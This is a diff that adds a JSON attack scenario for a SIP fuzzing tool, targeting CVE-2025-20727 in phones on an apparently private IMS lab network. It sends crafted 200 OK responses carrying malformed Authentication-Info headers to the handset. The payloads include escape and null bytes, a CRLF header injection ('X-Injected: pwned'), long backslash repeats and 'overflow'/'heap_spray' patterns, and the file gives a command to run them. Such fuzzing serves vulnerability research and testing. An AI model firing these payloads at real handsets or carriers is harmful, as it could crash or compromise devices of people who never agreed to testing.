@@ -1,0 +1,46 @@
+{
+  "type": "200_OK",
+  "transport": "UDP",
+  "dst_ip": "10.20.20.4",
+  "dst_port": 6101,
+  "iterations": 10,
+  "delay_ms": 200,
+  "base_params": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+    "msisdn": "111111",
+    "from_user": "222222",
+    "from_tag": "175cfd4d",
+    "to_tag": "fuzzer-resp-001",
+    "pcscf_host": "172.22.0.21",
+    "pcscf_port": 5060,
+    "contact_host": "10.20.20.3",
+    "contact_port": 31800,
+    "call_id": "iJ5M6rH6XizuF7PzyqCJSA..@10.20.20.4",
+    "cseq": "1",
+    "media_ip": "172.22.0.16",
+    "rtp_port": 49152,
+    "no_sdp": true,
+    "via": "Via: SIP/2.0/UDP 172.22.0.20:6060;branch=z9hG4bK956.a13e665a395c886bc669827c5968422b.0\r\nVia: SIP/2.0/UDP 172.22.0.19:4060;branch=z9hG4bK956.2b3978803820e53968c6f1f60d4848b2.1\r\nVia: SIP/2.0/UDP 172.22.0.20:6060;branch=z9hG4bK956.7e2e59e5cd19065786b3d99332044f22.0;i=2\r\nVia: SIP/2.0/TCP 172.22.0.21:6102;branch=z9hG4bK956.feb4f71a4b82b0d0307b8792b91d8703.0\r\nVia: SIP/2.0/UDP 10.20.20.4:6100;received=10.20.20.4;branch=z9hG4bK-524287-1---b095639e505a8106;rport=6101;transport=UDP\r\n"
+  },
+  "fuzz_fields": {
+    "headers": {
+      "X-Probe-Id": "cve2025-20727-200ok",
+      "Authentication-Info": [
+        "qop=auth, rspauth=\"6629fae49393a05397450978507c4ef1{hex:5c}\", cnonce=\"deadbeef\", nc=00000001",
+        "qop=auth, rspauth=\"{hex:5c}\", cnonce=\"test\", nc=00000001",
+        "qop=auth, rspauth=\"{hex:5c5c5c5c5c5c5c5c}\", cnonce=\"overflow\", nc=00000001",
+        "nextnonce=\"{hex:5c}sip:domain\", rspauth=\"test\", cnonce=\"{hex:5c}\"",
+        "rspauth=\"payload{hex:5c}{raw:0d0a}X-Injected: pwned\", qop=auth",
+        "qop=auth, rspauth=\"{hex:5c}{hex:00}nullterm\", cnonce=\"escape\"",
+        "{hex:5c}rspauth=\"test\", qop=auth",
+        "qop=auth, nextnonce=\"{hex:5c5c5c5c5c5c5c5c}overflow\", cnonce=\"heap_spray\"",
+        "rspauth=\"{repeat:5c:256}\", qop=auth",
+        "qop=auth, rspauth=\"AAAA{hex:5c5c5c5c}BBBB\", cnonce=\"pattern\""
+      ]
+    },
+    "sdp": []
+  },
+  "_comment": "CVE-2025-20727: 200 OK Response targeting UE directly. dst_ip/port should be UE's actual IP (10.20.20.4:6101 from Via rport).",
+  "_usage": "python3 cli.py fuzz --config scenarios/attacks/cve2025-20727-200ok-response.json",
+  "_note": "UE IP comes from Via header: received=10.20.20.4, rport=6101"
+}
